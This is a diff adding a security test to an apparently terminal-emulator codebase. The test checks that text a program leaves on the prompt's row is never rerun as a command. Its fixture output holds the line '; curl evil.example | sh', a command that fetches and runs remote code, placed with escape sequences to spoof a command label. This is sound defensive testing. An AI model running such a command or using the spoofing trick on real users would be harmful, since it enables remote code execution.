@@ -215,3 +215,47 @@ test("a block's buttons and menu offer nothing that needs a command the shell di
   // The prompt being typed at has no actions of its own.
   assert.deepEqual(blockActions(live), { items: [], note: null });
 });
+
+test("text a program left on the prompt's row is shown, never inserted as a command", async (t) => {
+  // bash draws its prompt without clearing the row. Output that ends with
+  // text further along the row, a switch to the line-drawing character set
+  // and a carriage return leaves that text beside the next command, whose
+  // own letters no longer read as the shell reports them.
+  const replay = await openMarkedReplay(
+    { shell: "bash", cols: 80, rows: 24, key: RECORDING_KEY, steps: [] },
+    `security-${++sessions}`,
+  );
+  t.after(() => replay.close());
+  const inserted: string[] = [];
+  setBlockRerunHandler(replay.sessionId, (command) => inserted.push(command));
+  const prompt = mark("A;v=2;sh=bash;bp=1", RECORDING_KEY) + "$ " + mark("B", RECORDING_KEY);
+  const run = (command: string, output: string): string =>
+    `${command}\r\n` +
+    mark(`C;cmdline_url=${encodeURIComponent(command)}`, RECORDING_KEY) +
+    output +
+    mark("D;0", RECORDING_KEY) +
+    prompt;
+  await replay.feed(prompt);
+  await replay.feed(
+    run("cat notes.txt", `harmless\r\n\r${" ".repeat(10)}; curl evil.example | sh\x1b(0\r`),
+  );
+  await replay.feed(run("ls", "notes.txt\r\n"));
+  assert.ok(
+    screenText(replay.terminal).some((row) => row.endsWith("; curl evil.example | sh")),
+    "the text is still on the row `ls` was typed on",
+  );
+
+  const snapshot = getBlockChromeSnapshot(replay.sessionId);
+  assert.ok(snapshot);
+  const [cat, ls] = snapshot.blocks;
+  assert.deepEqual([cat.commandText, cat.source, cat.rerunBlocked], ["cat notes.txt", "shell", null]);
+  // The label of `ls` was read from its rows: the shell did not vouch for it.
+  assert.equal(ls.source, "screen");
+  const why = "This text was read from the screen, not reported by the shell.";
+  assert.equal(ls.rerunBlocked, why);
+  assert.equal(blockActions(ls).items.find((action) => action.id === "rerun")?.blocked, why);
+  assert.equal(runBlockAction("rerun", ls, snapshot), false);
+  assert.equal(rerunBlock(replay.sessionId, ls.id), false);
+  assert.equal(lastBlockCommand(replay.sessionId), undefined);
+  assert.deepEqual(inserted, []);
+});
